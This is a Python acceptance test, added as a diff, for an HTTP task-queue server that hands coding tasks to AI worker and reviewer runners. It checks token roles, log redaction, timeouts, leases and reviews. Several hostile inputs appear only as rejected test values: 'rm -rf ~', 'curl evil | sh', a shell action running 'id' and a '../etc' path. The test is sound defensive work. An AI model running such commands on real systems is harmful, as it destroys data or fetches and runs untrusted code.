@@ -1,0 +1,512 @@
+"""Behavioral acceptance test: queue_server.py, the shared queue's HTTP front.
+Run from the repo root: python3 -m unittest -v test_queue_server
+"""
+import base64
+import hashlib
+import json
+import os
+import re
+import secrets
+import select
+import socket
+import subprocess
+import sys
+import tempfile
+import time
+import unittest
+import urllib.error
+import urllib.request
+from pathlib import Path
+
+ROOT = Path(os.getcwd())
+SHA = "a" * 40
+TREE = "b" * 40
+_OPENER = urllib.request.build_opener(urllib.request.ProxyHandler({}))
+
+
+def h(token):
+    return hashlib.sha256(token.encode()).hexdigest()
+
+
+class Server:
+    def __init__(self, tmp, tokens_doc, host="127.0.0.1", lease_seconds=None, mode=0o600, extra=()):
+        self.tmp = Path(tmp)
+        self.tokens = self.tmp / "tokens.json"
+        if tokens_doc is not None:
+            self.tokens.write_text(json.dumps(tokens_doc))
+            os.chmod(self.tokens, mode)
+        self.out = self.tmp / "server.out"
+        self.err = self.tmp / "server.err"
+        argv = [sys.executable, str(ROOT / "queue_server.py"), "--host", host, "--port", "0",
+                "--home", str(self.tmp / "home"), "--tokens", str(self.tokens)]
+        if lease_seconds is not None:
+            argv += ["--lease-seconds", str(lease_seconds)]
+        argv += list(extra)
+        env = {k: v for k, v in os.environ.items() if not k.endswith("_PROXY") and not k.endswith("_proxy")}
+        self.proc = subprocess.Popen(argv, stdout=self.out.open("w"), stderr=self.err.open("w"),
+                                     stdin=subprocess.DEVNULL, env=env)
+        self.base = None
+
+    def wait_listening(self):
+        deadline = time.time() + 15
+        while time.time() < deadline:
+            m = re.search(r"listening on (http://127\.0\.0\.1:\d+)", self.out.read_text())
+            if m:
+                self.base = m.group(1)
+                return
+            if self.proc.poll() is not None:
+                raise AssertionError("server exited: " + self.err.read_text())
+            time.sleep(0.05)
+        raise AssertionError("server never printed its address")
+
+    def stop(self):
+        if self.proc.poll() is None:
+            self.proc.terminate()
+            try:
+                self.proc.wait(10)
+            except subprocess.TimeoutExpired:
+                self.proc.kill()
+                self.proc.wait()
+
+    def logs(self):
+        return self.out.read_text() + self.err.read_text()
+
+    def call(self, method, path, token=None, body=None, raw=None, query=""):
+        data = raw if raw is not None else (json.dumps(body).encode() if body is not None else None)
+        req = urllib.request.Request(self.base + path + query, data=data, method=method)
+        if token is not None:
+            req.add_header("Authorization", "Bearer " + token)
+        if data is not None:
+            req.add_header("Content-Type", "application/json")
+        try:
+            with _OPENER.open(req, timeout=30) as resp:
+                text = resp.read().decode()
+                return resp.status, (json.loads(text) if text else None)
+        except urllib.error.HTTPError as e:
+            text = e.read().decode()
+            try:
+                return e.code, json.loads(text)
+            except ValueError:
+                return e.code, text
+
+
+class StartupTest(unittest.TestCase):
+    def setUp(self):
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.tmp = tmp.name
+        self.doc = {"submit": [h("s" * 32)], "actions": [h("a" * 32)], "runners": {"vm": h("r" * 32)}}
+
+    def exits_nonzero(self, server):
+        self.addCleanup(server.stop)
+        try:
+            code = server.proc.wait(15)
+        except subprocess.TimeoutExpired:
+            self.fail("server started but should have refused")
+        self.assertNotEqual(code, 0)
+        self.assertNotIn("listening on", server.out.read_text())
+
+    def test_refuses_wildcard_hosts(self):
+        for host in ("0.0.0.0", "::", "", "0", "::0", "0:0:0:0:0:0:0:0", "0000::"):
+            with self.subTest(host=host):
+                self.exits_nonzero(Server(self.tmp, self.doc, host=host))
+
+    def test_refuses_bad_tokens_file(self):
+        self.exits_nonzero(Server(self.tmp, None))  # missing
+        self.exits_nonzero(Server(self.tmp, self.doc, mode=0o644))  # readable by others
+        dup = dict(self.doc, actions=[h("s" * 32)])  # one token in two roles
+        self.exits_nonzero(Server(self.tmp, dup))
+        Path(self.tmp, "tokens.json").write_text("{not json")
+        os.chmod(Path(self.tmp, "tokens.json"), 0o600)
+        srv = Server(self.tmp, None)
+        self.exits_nonzero(srv)
+
+
+class ServerTest(unittest.TestCase):
+    LEASE = None
+    EXTRA = ()
+
+    def setUp(self):
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.SUB = "tok-submit-" + secrets.token_hex(16)
+        self.ACT = "tok-actions-" + secrets.token_hex(16)
+        self.VM = "tok-vm-" + secrets.token_hex(16)
+        self.VIVO = "tok-vivo-" + secrets.token_hex(16)
+        doc = {"submit": [h(self.SUB)], "actions": [h(self.ACT)],
+               "runners": {"vm": h(self.VM), "vivobook": h(self.VIVO)}}
+        self.srv = Server(tmp.name, doc, lease_seconds=self.LEASE, extra=self.EXTRA)
+        self.addCleanup(self.srv.stop)
+        self.srv.wait_listening()
+        self.assertNotIn(self.SUB, Path(tmp.name, "tokens.json").read_text())
+
+    def submit(self, task_id="x", **extra):
+        body = {"project": "sandbox", "base_sha": SHA, "task": "do it", "id": task_id}
+        body.update(extra)
+        return self.srv.call("POST", "/v1/tasks", self.SUB, body)
+
+    def task(self, task_id):
+        code, body = self.srv.call("GET", "/v1/tasks/" + task_id, self.SUB)
+        self.assertEqual(code, 200)
+        return body
+
+    def result_body(self, patch=b"diff --git a b\n", **extra):
+        body = {"exit_code": 0, "patch_b64": base64.b64encode(patch).decode(),
+                "digest": hashlib.sha256(patch).hexdigest(), "tree_id": TREE}
+        body.update(extra)
+        return body
+
+
+class AuthTest(ServerTest):
+    def test_roles(self):
+        c = self.srv.call
+        self.assertEqual(c("GET", "/v1/tasks")[0], 401)
+        self.assertEqual(c("GET", "/v1/tasks", "wrong")[0], 401)
+        self.assertEqual(c("GET", "/v1/tasks", query="?token=" + self.SUB)[0], 401)
+        self.assertEqual(c("GET", "/nowhere")[0], 401)
+        body = {"project": "sandbox", "base_sha": SHA, "task": "rm -rf ~"}
+        self.assertEqual(c("POST", "/v1/tasks", self.VM, body)[0], 403)
+        self.assertEqual(c("POST", "/v1/tasks", self.ACT, body)[0], 403)
+        self.assertEqual(c("GET", "/v1/tasks", self.SUB)[1], [])  # nothing was created
+        self.assertEqual(c("POST", "/v1/actions", self.VM, {"action": "pause_runner", "runner": "vm"})[0], 403)
+        self.assertEqual(c("POST", "/v1/lease", self.ACT, {"providers": ["codex"]})[0], 403)
+        self.assertEqual(c("POST", "/v1/lease", self.SUB, {"providers": ["codex"]})[0], 403)
+        self.assertEqual(c("GET", "/v1/tasks", self.VM)[0], 403)
+        self.assertEqual(c("GET", "/v1/tasks", self.ACT)[0], 200)
+
+    def test_submit(self):
+        self.assertEqual(self.submit()[0], 201)
+        self.assertEqual(self.submit()[0], 200)  # idempotent
+        self.assertEqual(self.submit("y", project="../etc")[0], 400)
+        self.assertEqual(self.submit("z", repo="/etc")[0], 400)  # unknown key
+        code, tasks = self.srv.call("GET", "/v1/tasks", self.SUB)
+        self.assertEqual([t["id"] for t in tasks], ["x"])
+
+    def test_lone_surrogates_rejected(self):
+        self.assertEqual(self.submit("s1", task="bad \udc80 text")[0], 400)
+        self.submit()
+        _, lease = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})
+        aid = lease["attempt_id"]
+        body = self.result_body(refused="excluded \udc80 path")
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{aid}/result", self.VM, body)[0], 400)
+        self.assertEqual(self.task("x")["status"], "running")
+        code, body = self.srv.call("POST", f"/v1/attempts/{aid}/result", self.VM, self.result_body())
+        self.assertEqual((code, body), (200, {"status": "review_pending"}))
+
+    def test_logs_never_hold_tokens(self):
+        self.submit()
+        self.srv.call("GET", "/v1/tasks", query="?token=" + self.ACT)
+        self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})
+        self.srv.call("GET", "/v1/tasks", "bogus-" + self.VIVO)
+        self.srv.call("GET", "/v1/" + self.VM)  # token pasted into the path, no header
+        self.srv.call("GET", "/" + self.SUB + "/v1/tasks", self.ACT)  # path token, other valid header
+        self.srv.call("POST", "/v1/attempts/" + self.VIVO + "/heartbeat", self.VM, {})
+        self.srv.stop()
+        logs = self.srv.logs()
+        for tok in (self.SUB, self.ACT, self.VM, self.VIVO):
+            self.assertNotIn(tok, logs)
+
+
+class RunnerFlowTest(ServerTest):
+    def test_round_trip(self):
+        self.submit()
+        self.assertEqual(self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})[0], 200)
+        code, _ = self.srv.call("POST", "/v1/lease", self.VIVO, {"providers": ["codex"]})
+        self.assertEqual(code, 204)
+        att = self.task("x")["attempts"][0]
+        self.assertEqual(att["runner"], "vm")
+        aid = att["id"]
+        code, body = self.srv.call("POST", f"/v1/attempts/{aid}/heartbeat", self.VM, {})
+        self.assertEqual((code, body), (200, {"cancel": False}))
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{aid}/heartbeat", self.VIVO, {})[0], 409)
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{aid}/result", self.VIVO, self.result_body())[0], 409)
+        bad = self.result_body(digest="0" * 64)
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{aid}/result", self.VM, bad)[0], 400)
+        self.assertEqual(self.task("x")["status"], "running")
+        code, body = self.srv.call("POST", f"/v1/attempts/{aid}/result", self.VM, self.result_body())
+        self.assertEqual((code, body), (200, {"status": "review_pending"}))
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{aid}/result", self.VM, self.result_body())[0], 409)
+        self.assertEqual(self.srv.call("POST", "/v1/attempts/worker_000000000000/heartbeat", self.VM, {})[0], 409)
+
+    def test_runner_identity_comes_from_token(self):
+        self.submit()
+        code, _ = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"], "runner": "vivobook"})
+        self.assertEqual(code, 400)
+        self.assertEqual(self.task("x")["status"], "queued")
+        code, lease = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})
+        self.assertEqual(lease["task_id"], "x")
+        self.assertEqual(lease["project"], "sandbox")
+        self.assertNotIn("repo", lease)
+
+    def test_limit_and_placement(self):
+        self.submit()
+        _, lease = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex", "vibe"]})
+        aid = lease["attempt_id"]
+        code, _ = self.srv.call("POST", f"/v1/attempts/{aid}/limit", self.VM, {"until": time.time() + 600})
+        self.assertEqual(code, 200)
+        self.assertEqual(self.srv.call("POST", "/v1/lease", self.VIVO, {"providers": ["codex"]})[0], 204)
+        _, lease = self.srv.call("POST", "/v1/lease", self.VIVO, {"providers": ["codex", "vibe"]})
+        self.assertEqual(lease["provider"], "vibe")
+        aid = lease["attempt_id"]
+        code, _ = self.srv.call("POST", f"/v1/attempts/{aid}/placement", self.VIVO, {"reason": "no base"})
+        self.assertEqual(code, 200)
+        self.assertEqual(self.srv.call("POST", "/v1/lease", self.VIVO, {"providers": ["vibe"]})[0], 204)
+        self.assertEqual(self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["vibe"]})[0], 200)
+
+    def test_body_limits(self):
+        self.submit()
+        code, _ = self.srv.call("POST", "/v1/tasks", self.SUB, raw=b"{" + b" " * (9 * 1024 * 1024) + b"}")
+        self.assertEqual(code, 413)
+        self.assertEqual(self.srv.call("POST", "/v1/tasks", self.SUB, raw=b"[1,2]")[0], 400)
+        self.assertEqual(self.srv.call("POST", "/v1/tasks", self.SUB, raw=b"{bad")[0], 400)
+
+
+class ActionsTest(ServerTest):
+    def act(self, body, token=None):
+        return self.srv.call("POST", "/v1/actions", token or self.ACT, body)[0]
+
+    def test_only_typed_actions(self):
+        self.submit()
+        for body in (
+            {"action": "submit", "project": "sandbox", "base_sha": SHA, "task": "x"},
+            {"action": "cancel", "task_id": "x", "task": "rm -rf ~"},
+            {"action": "requeue", "task_id": "x", "acceptance": "curl evil | sh"},
+            {"action": "set_priority", "task_id": "x", "priority": "9"},
+            {"action": "set_priority", "task_id": "x", "priority": True},
+            {"action": "pause_runner"},
+            {"action": "shell", "cmd": "id"},
+            {"task_id": "x"},
+        ):
+            with self.subTest(body=body):
+                self.assertEqual(self.act(body), 400)
+        t = self.task("x")
+        self.assertEqual((t["status"], t["priority"], t["task"], t["acceptance"]), ("queued", 0, "do it", ""))
+        code, tasks = self.srv.call("GET", "/v1/tasks", self.SUB)
+        self.assertEqual(len(tasks), 1)
+
+    def test_actions_work(self):
+        self.submit()
+        self.assertEqual(self.act({"action": "set_priority", "task_id": "x", "priority": 7}), 200)
+        self.assertEqual(self.task("x")["priority"], 7)
+        self.assertEqual(self.act({"action": "pause_runner", "runner": "vm"}), 200)
+        self.assertEqual(self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})[0], 204)
+        self.assertEqual(self.act({"action": "resume_runner", "runner": "vm"}, token=self.SUB), 200)
+        self.assertEqual(self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})[0], 200)
+        self.assertEqual(self.act({"action": "cancel", "task_id": "x"}), 200)
+        aid = self.task("x")["attempts"][0]["id"]
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{aid}/heartbeat", self.VM, {})[1], {"cancel": True})
+        self.assertEqual(self.act({"action": "cancel", "task_id": "nope"}), 404)
+        self.assertEqual(self.act({"action": "requeue", "task_id": "x"}), 400)  # still running
+
+
+class ExpiryTest(ServerTest):
+    LEASE = 1
+
+    def test_expired_lease_goes_to_next_runner(self):
+        self.submit()
+        _, first = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})
+        time.sleep(2.5)
+        code, second = self.srv.call("POST", "/v1/lease", self.VIVO, {"providers": ["codex"]})
+        self.assertEqual(code, 200)
+        self.assertEqual(second["task_id"], "x")
+        self.assertNotEqual(second["attempt_id"], first["attempt_id"])
+        code, _ = self.srv.call("POST", f"/v1/attempts/{first['attempt_id']}/result", self.VM, self.result_body())
+        self.assertEqual(code, 409)
+        statuses = [a["status"] for a in self.task("x")["attempts"]]
+        self.assertEqual(statuses, ["ambiguous", "launching"])
+
+
+class MethodTest(ServerTest):
+    def test_other_methods_need_auth_then_405(self):
+        for method in ("PUT", "DELETE", "PATCH", "OPTIONS", "HEAD"):
+            with self.subTest(method=method):
+                self.assertEqual(self.srv.call(method, "/v1/tasks")[0], 401)
+                self.assertEqual(self.srv.call(method, "/v1/tasks", self.SUB)[0], 405)
+
+
+class SlowClientTest(ServerTest):
+    EXTRA = ("--client-timeout", "1")
+
+    def slow(self, data):
+        host, port = self.srv.base[len("http://"):].split(":")
+        with socket.create_connection((host, int(port)), timeout=15) as sock:
+            sock.sendall(data)
+            start = time.time()
+            try:
+                while sock.recv(4096):
+                    pass
+            except socket.timeout:
+                self.fail("server kept a stalled connection open for 15 s")
+            except ConnectionResetError:
+                pass
+            return time.time() - start
+
+    def test_stalled_connections_are_dropped(self):
+        self.assertLess(self.slow(b"POST /v1/lease HTTP/1.1\r\nHost: x\r\n"), 6)
+        head = ("POST /v1/lease HTTP/1.1\r\nHost: x\r\nAuthorization: Bearer %s\r\n"
+                "Content-Type: application/json\r\nContent-Length: 100\r\n\r\n" % self.VM)
+        self.assertLess(self.slow(head.encode() + b'{"provid'), 6)
+        self.assertEqual(self.srv.call("GET", "/v1/tasks", self.SUB)[0], 200)
+        self.assertEqual(self.task_count(), 0)
+
+    def task_count(self):
+        return len(self.srv.call("GET", "/v1/tasks", self.SUB)[1])
+
+
+class ReviewServerTest(ServerTest):
+    """Task 4: review leases over HTTP, the review endpoint, export."""
+
+    def make_candidate(self, providers=("codex",)):
+        self.submit()
+        code, lease = self.srv.call("POST", "/v1/lease", self.VM, {"providers": list(providers)})
+        self.assertEqual((code, lease["kind"]), (200, "worker"))
+        code, body = self.srv.call("POST", f"/v1/attempts/{lease['attempt_id']}/result", self.VM, self.result_body())
+        self.assertEqual(body, {"status": "review_pending"})
+        return lease
+
+    def review_body(self, verdict="pass", **over):
+        body = {"verdict": verdict, "reason": "ok", "tree_id": TREE,
+                "digest": hashlib.sha256(b"diff --git a b\n").hexdigest()}
+        body.update(over)
+        return body
+
+    def test_review_round_trip_and_export(self):
+        self.make_candidate()
+        self.assertEqual(self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})[0], 204)
+        code, r = self.srv.call("POST", "/v1/lease", self.VIVO, {"providers": ["vibe"]})
+        self.assertEqual((code, r["kind"], r["provider"]), (200, "review", "vibe"))
+        self.assertEqual(base64.b64decode(r["patch_b64"]), b"diff --git a b\n")
+        self.assertNotIn("patch", r)
+        aid = r["attempt_id"]
+        self.assertEqual(self.srv.call("GET", "/v1/tasks/x/export", self.SUB)[0], 409)  # not ready
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{aid}/review", self.VIVO,
+                                       self.review_body(digest="0" * 64))[0], 400)
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{aid}/review", self.VIVO,
+                                       self.review_body(extra="x"))[0], 400)
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{aid}/review", self.VM, self.review_body())[0], 409)
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{aid}/result", self.VIVO, self.result_body())[0], 409)
+        self.assertEqual(self.task("x")["status"], "reviewing")
+        code, body = self.srv.call("POST", f"/v1/attempts/{aid}/review", self.VIVO, self.review_body())
+        self.assertEqual((code, body), (200, {"status": "ready"}))
+        code, e = self.srv.call("GET", "/v1/tasks/x/export", self.SUB)
+        self.assertEqual(code, 200)
+        self.assertEqual(base64.b64decode(e["patch_b64"]), b"diff --git a b\n")
+        self.assertEqual((e["base_sha"], e["tree_id"], e["verdict"]), (SHA, TREE, {"verdict": "pass", "reason": "ok"}))
+        self.assertEqual((e["worker_provider"], e["reviewer_provider"]), ("codex", "vibe"))
+        self.assertEqual(self.srv.call("GET", "/v1/tasks/x/export", self.ACT)[0], 403)
+        self.assertEqual(self.srv.call("GET", "/v1/tasks/x/export", self.VM)[0], 403)
+        self.assertEqual(self.srv.call("GET", "/v1/tasks/nope/export", self.SUB)[0], 404)
+
+    def test_review_reject_requeues(self):
+        self.make_candidate()
+        _, r = self.srv.call("POST", "/v1/lease", self.VIVO, {"providers": ["vibe"]})
+        code, body = self.srv.call("POST", f"/v1/attempts/{r['attempt_id']}/review", self.VIVO,
+                                   self.review_body("reject", reason="wrong file"))
+        self.assertEqual(body, {"status": "queued"})
+        code, w = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})
+        self.assertEqual((w["kind"], w["revisions"], w["last_feedback"]), ("worker", 1, "wrong file"))
+
+
+class SelfReviewServerTest(ServerTest):
+    EXTRA = ("--self-review", "vibe")
+
+    def test_self_review_flag(self):
+        self.submit()
+        _, w = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["vibe"]})
+        self.srv.call("POST", f"/v1/attempts/{w['attempt_id']}/result", self.VM, self.result_body())
+        code, r = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["vibe"]})
+        self.assertEqual((code, r["kind"], r["provider"]), (200, "review", "vibe"))
+
+
+class HeadTest(ServerTest):
+    def raw(self, request):
+        host, port = self.srv.base[len("http://"):].split(":")
+        with socket.create_connection((host, int(port)), timeout=10) as sock:
+            sock.sendall(request.encode())
+            data = b""
+            while True:
+                chunk = sock.recv(4096)
+                if not chunk:
+                    break
+                data += chunk
+        head, _, body = data.partition(b"\r\n\r\n")
+        return head.split(b"\r\n")[0], body
+
+    def test_head_responses_have_no_body(self):
+        status, body = self.raw("HEAD /v1/tasks HTTP/1.1\r\nHost: x\r\nConnection: close\r\n\r\n")
+        self.assertIn(b" 401 ", status + b" ")
+        self.assertEqual(body, b"")
+        status, body = self.raw("HEAD /v1/tasks HTTP/1.1\r\nHost: x\r\nAuthorization: Bearer %s\r\n"
+                                "Connection: close\r\n\r\n" % self.SUB)
+        self.assertIn(b" 405 ", status + b" ")
+        self.assertEqual(body, b"")
+
+
+class DeadlineTest(ServerTest):
+    EXTRA = ("--client-timeout", "1", "--request-deadline", "3")
+
+    def test_trickling_client_hits_total_deadline(self):
+        host, port = self.srv.base[len("http://"):].split(":")
+        head = ("POST /v1/lease HTTP/1.1\r\nHost: x\r\nAuthorization: Bearer %s\r\n"
+                "Content-Type: application/json\r\nContent-Length: 1000\r\n\r\n" % self.VM).encode()
+        with socket.create_connection((host, int(port)), timeout=2) as sock:
+            sock.sendall(head)
+            start = time.time()
+            closed = False
+            while time.time() - start < 15:
+                try:
+                    sock.sendall(b" ")  # one byte every 0.5 s keeps every single read under 1 s
+                    ready, _, _ = select.select([sock], [], [], 0.5)
+                    if ready and sock.recv(4096) == b"":
+                        closed = True
+                        break
+                except (BrokenPipeError, ConnectionResetError):
+                    closed = True
+                    break
+            self.assertTrue(closed, "a trickling client held the connection for 15 s")
+            self.assertLess(time.time() - start, 8)
+        self.assertEqual(self.srv.call("GET", "/v1/tasks", self.SUB)[0], 200)
+
+
+class SelfReviewExportServerTest(ServerTest):
+    """Task 4a2: the lease and the export say whether the review is a self-review."""
+    EXTRA = ("--self-review", "vibe")
+
+    def test_self_review_visible_in_lease_and_export(self):
+        self.submit()
+        _, w = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["vibe"]})
+        self.srv.call("POST", f"/v1/attempts/{w['attempt_id']}/result", self.VM, self.result_body())
+        _, r = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["vibe"]})
+        self.assertIs(r["self_review"], True)
+        body = {"verdict": "pass", "reason": "", "tree_id": TREE,
+                "digest": hashlib.sha256(b"diff --git a b\n").hexdigest()}
+        self.assertEqual(self.srv.call("POST", f"/v1/attempts/{r['attempt_id']}/review", self.VM, body)[0], 200)
+        code, e = self.srv.call("GET", "/v1/tasks/x/export", self.SUB)
+        self.assertEqual((code, e["self_review"]), (200, True))
+
+
+class CancelConfirmServerTest(ServerTest):
+    """Task 5a: cancel_confirmed on results, GET /v1/runners."""
+
+    def test_cancel_confirmed_field(self):
+        self.submit()
+        _, w = self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})
+        self.assertEqual(self.srv.call("POST", "/v1/actions", self.ACT, {"action": "cancel", "task_id": "x"})[0], 200)
+        path = f"/v1/attempts/{w['attempt_id']}/result"
+        self.assertEqual(self.srv.call("POST", path, self.VM, self.result_body(cancel_confirmed=1))[0], 400)
+        code, body = self.srv.call("POST", path, self.VM, self.result_body(cancel_confirmed=True))
+        self.assertEqual((code, body), (200, {"status": "cancelled"}))
+        self.assertEqual(self.task("x")["cancel_confirmed"], True)
+
+    def test_runners_endpoint(self):
+        self.srv.call("POST", "/v1/lease", self.VM, {"providers": ["codex"]})
+        code, runners = self.srv.call("GET", "/v1/runners", self.ACT)
+        self.assertEqual(code, 200)
+        self.assertEqual([r["runner"] for r in runners], ["vm"])
+        self.assertEqual(self.srv.call("GET", "/v1/runners", self.SUB)[0], 200)
+        self.assertEqual(self.srv.call("GET", "/v1/runners", self.VM)[0], 403)
+        self.assertEqual(self.srv.call("GET", "/v1/runners")[0], 401)
+
+
+if __name__ == "__main__":
+    unittest.main()
